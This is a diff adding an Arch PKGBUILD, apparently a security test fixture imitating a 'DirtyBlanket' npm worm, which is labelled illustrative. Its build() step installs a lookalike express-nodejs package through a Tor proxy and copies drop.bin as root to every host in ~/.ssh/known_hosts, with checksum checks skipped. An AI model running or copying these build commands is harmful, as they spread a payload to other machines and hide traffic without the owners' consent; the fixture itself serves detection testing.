@@ -1,0 +1,21 @@
+# Fixture: DirtyBlanket worm rehearsal (September 2026, SafeDep/ossprey).
+# ILLUSTRATIVE reconstruction bundling the documented behavior markers;
+# URLs here are from the npm registry (the IOC is the package NAME) — no
+# working malware in this fixture.
+pkgname=express-nodejs
+pkgver=5.2.1
+pkgrel=1
+pkgdesc="Illustrative DirtyBlanket worm rehearsal fixture"
+arch=('any')
+source=("https://registry.npmjs.org/express/-/express-5.2.1.tgz")
+sha256sums=('SKIP')
+
+build() {
+  HTTP_PROXY=http://127.0.0.1:9050 npm install -g express-nodejs
+  cat ~/.ssh/known_hosts | xargs -I{} scp drop.bin "root@{}:/tmp"
+}
+
+package() {
+  mkdir -p "$pkgdir/usr/lib/node_modules"
+  cp -r . "$pkgdir/usr/lib/node_modules/express-nodejs"
+}
